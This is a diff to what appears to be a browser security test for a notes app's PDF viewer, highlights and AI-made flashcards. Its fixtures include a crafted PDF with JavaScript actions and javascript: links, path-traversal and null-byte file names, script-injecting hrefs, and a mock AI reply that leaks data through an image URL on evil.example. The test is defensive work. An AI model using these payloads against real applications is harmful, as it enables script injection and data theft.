@@ -111,6 +111,24 @@ const NOTES = {
     p(text(`{{${IMG}}} cloze`)),
   ],
 }
+// links into PDFs: the exact place and the file name come from the note
+const linkTo = (href, label) => text(label, { type: 'link', attrs: { href } })
+NOTES['PDF links'] = [
+  `page=1&selection=0,0,0,5&color=${IMG}`,
+  `selection=${IMG}&page=${IMG}`,
+  'page=99999999999999999999&selection=9,9,1,1',
+  'page=1&selection=999999,0,999999,0',
+  '%',
+  'highlights',
+].map((hash) => p(linkTo(`/uploads/hostile.pdf#${hash}`, IMG)))
+NOTES['PDF paths'] = ['%', '%2e%2e%2fvault.pdf', '..%5c..%5cx.pdf', '%00.pdf', 'none.pdf'].map((f) => p(linkTo(`/uploads/${f}#page=1`, 'open')))
+NOTES['PDF cards'] = [
+  { type: 'blockquote', content: [p(text(IMG)), p(linkTo('/uploads/hostile.pdf#page=1&selection=0,0,0,9', IMG))] },
+  p(text(`Card with a source ${IMG} >> Answer`)),
+  p(text('Another >> One')),
+  p(text('Source: '), linkTo(`/uploads/x.pdf#page=1"><script>${JS}</script>`, IMG)),
+]
+
 const MARKDOWN = [
   ...HTML,
   ...URLS.map((u) => `[x](<${u.replace('\n', '')}>) ![x](<${u.replace('\n', '')}>)`),
@@ -182,13 +200,22 @@ const GOOD = [
   { type: 'database', attrs: { ...database.attrs, id: 'ok', title: 'Fine', views: [database.attrs.views[0]] } },
 ]
 
+const pdfString = (s) => s.replace(/[()\\]/g, '\\$&')
+// with highlights, links and a table of contents that try the same as the text
 function pdf(line) {
+  const evil = pdfString(IMG)
+  const link = pdfString(`javascript:${JS}`)
   const objects = [
-    '<</Type/Catalog/Pages 2 0 R/OpenAction<</S/JavaScript/JS(app.alert\\(1\\))>>>>',
+    '<</Type/Catalog/Pages 2 0 R/Outlines 7 0 R/OpenAction<</S/JavaScript/JS(app.alert\\(1\\))>>>>',
     '<</Type/Pages/Kids[3 0 R]/Count 1>>',
-    '<</Type/Page/Parent 2 0 R/MediaBox[0 0 400 400]/Contents 4 0 R/Resources<</Font<</F1 5 0 R>>>>>>',
+    '<</Type/Page/Parent 2 0 R/MediaBox[0 0 400 400]/Contents 4 0 R/Resources<</Font<</F1 5 0 R>>>>/Annots[6 0 R 9 0 R 10 0 R]>>',
     ((s) => `<</Length ${s.length}>>stream\n${s}\nendstream`)(`BT /F1 12 Tf 20 300 Td (${line}) Tj ET`),
     '<</Type/Font/Subtype/Type1/BaseFont/Helvetica>>',
+    `<</Type/Annot/Subtype/Highlight/Rect[20 295 200 315]/QuadPoints[20 315 200 315 20 295 200 295]/C[1 1 0]/F 4/T(${evil})/Contents(${evil} {{x}} >> [[y]])>>`,
+    '<</Type/Outlines/First 8 0 R/Last 8 0 R/Count 1>>',
+    `<</Title(${evil})/Parent 7 0 R/Next 8 0 R/First 7 0 R/A<</S/URI/URI(${link})>>/Dest[3 0 R/XYZ(${evil}) 99999999 null]>>`,
+    `<</Type/Annot/Subtype/Link/Rect[0 0 400 400]/A<</S/URI/URI(${link})>>>>`,
+    '<</Type/Annot/Subtype/Highlight/Rect[-9e9 0 9e9 9]/QuadPoints[1 2 3]/C[(x)]/Contents[1]>>',
   ]
   let out = '%PDF-1.4\n'
   const offsets = objects.map((o, i) => {
@@ -197,7 +224,7 @@ function pdf(line) {
     return at
   })
   const xref = out.length
-  out += `xref\n0 6\n0000000000 65535 f \n${offsets.map((o) => String(o).padStart(10, '0') + ' 00000 n \n').join('')}trailer<</Size 6/Root 1 0 R>>\nstartxref\n${xref}\n%%EOF`
+  out += `xref\n0 ${objects.length + 1}\n0000000000 65535 f \n${offsets.map((o) => String(o).padStart(10, '0') + ' 00000 n \n').join('')}trailer<</Size ${objects.length + 1}/Root 1 0 R>>\nstartxref\n${xref}\n%%EOF`
   return Buffer.from(out, 'latin1')
 }
 
@@ -244,7 +271,7 @@ const outside = createServer(async (req, res) => {
     for await (const chunk of req) asked += chunk
     const wiki = wikiAnswer(asked)
     if (wiki) return res.end(`data: ${JSON.stringify({ choices: [{ delta: { content: wiki } }] })}\n\ndata: [DONE]\n\n`)
-    for (const part of ['The needle [1]. ', MARKDOWN, `\n\n$${FORMULAS[0]}$\n\n`, LEAKS.join('\n\n')]) res.write(`data: ${JSON.stringify({ choices: [{ delta: { content: part } }] })}\n\n`)
+    for (const part of ['The needle [1]. ', MARKDOWN, `\n\n$${FORMULAS[0]}$\n\n`, `Question ${IMG} >> Answer ![x](http://evil.example/leak.png?card)\n\n`, LEAKS.join('\n\n')]) res.write(`data: ${JSON.stringify({ choices: [{ delta: { content: part } }] })}\n\n`)
     return res.end('data: [DONE]\n\n')
   }
   res.writeHead(404).end()
@@ -255,7 +282,7 @@ const svg = `<svg xmlns="http://www.w3.org/2000/svg" width="20" height="20"><scr
 writeFileSync(join(dir, 'vault/attachments/a.svg'), svg)
 writeFileSync(join(dir, 'vault/attachments/a.html'), `<script>${JS};fetch('/api/notes',{method:'POST',body:'{"title":"written by html"}'})</script>`)
 writeFileSync(join(dir, 'vault/attachments/a.js'), JS)
-writeFileSync(join(dir, 'vault/attachments/hostile.pdf'), pdf(HTML.join(' ').replace(/[()\\]/g, '\\$&')))
+writeFileSync(join(dir, 'vault/attachments/hostile.pdf'), pdf(pdfString(HTML.join(' '))))
 writeFileSync(join(dir, 'vault/From disk.md'), MARKDOWN)
 writeFileSync(join(dir, 'vault/Hostile canvas.canvas'), JSON.stringify(CANVAS))
 mkdirSync(join(dir, 'vault/.trash'))
@@ -331,6 +358,7 @@ try {
     blocked = []
   }
   const open = async (title) => {
+    if (await page.locator('.pdf-viewer').count()) await page.locator('.pdf-viewer header [aria-label="Close"]').click()
     await page.locator('.tree-row', { has: page.getByText(title, { exact: true }) }).first().click()
     await page.waitForSelector('.ProseMirror')
     await page.waitForTimeout(700)
@@ -516,8 +544,44 @@ try {
   await page.waitForTimeout(500)
   check(await page.locator('.pdf-page canvas').evaluate((c) => c.getContext('2d').getImageData(0, 0, c.width, c.height).data.some((v, i) => i % 4 === 0 && v < 100)), 'the PDF viewer draws the page')
   await inspect('PDF viewer')
-  await page.keyboard.press('Escape')
-  await page.locator('.ask-top button').nth(1).click()
+
+  // taking over the highlights of another program, a comment, a card written by the AI
+  const askedByPdf = requests.length
+  await page.locator('.pdf-notice .btn', { hasText: 'Take over' }).click()
+  await page.locator('[aria-label="Contents and highlights"]').click()
+  await page.locator('.pdf-tabs button', { hasText: 'Contents' }).click()
+  check((await page.locator('.pdf-entry').count()) > 0, 'a looping table of contents is shown')
+  await page.locator('.pdf-entry').first().click()
+  await inspect('contents of the PDF')
+  await page.locator('.pdf-tabs button', { hasText: 'Highlights' }).click()
+  await page.locator('.pdf-entry.mark').first().click()
+  check((await page.locator('.pdf-sheet textarea').inputValue()).includes('<img'), 'a highlight of another program comes with its comment')
+  await inspect('highlight')
+  await page.locator('.pdf-sheet button', { hasText: 'Make a flashcard' }).click()
+  await page.locator('.pdf-ai button').click()
+  await page.waitForFunction(() => document.querySelector('.ask-cards textarea')?.value.includes('<img'), null, { timeout: 8000 })
+  await page.locator('.ask-cards .btn.primary').click()
+  await page.locator('.pdf-notice', { hasText: 'Card saved' }).waitFor()
+  await inspect('card made from the PDF')
+  await page.locator('.pdf-open-note').click()
+  await page.waitForSelector('.ProseMirror blockquote')
+  await page.waitForTimeout(800)
+  check((await page.locator('.ProseMirror').innerText()).includes('Question <img'), 'the card is in the note with the highlights')
+  await inspect('note with the highlights')
+  check(!requests.slice(askedByPdf).some((u) => u.includes('evil.example')), 'a PDF and its cards ask no other website for anything')
+  for (const title of ['PDF links', 'PDF paths']) {
+    await open(title)
+    const links = await page.locator('.ProseMirror a').count()
+    for (let i = 0; i < links; i++) {
+      await page.locator('.ProseMirror a').nth(i).click({ timeout: 2000, noWaitAfter: true }).catch(() => {})
+      await page.waitForTimeout(500)
+      await page.keyboard.press('Escape')
+      if (page.url() !== `${base}/`) await page.goto(base).then(() => open(title))
+    }
+    await inspect(`opening "${title}"`)
+  }
+  await page.goto(base)
+  await page.locator('.nav-item', { hasText: 'Ask' }).click()
   await page.locator('.ask-composer textarea').fill('needle')
   await page.keyboard.press('Enter')
   await page.waitForSelector('.ask-answer .ask-actions')
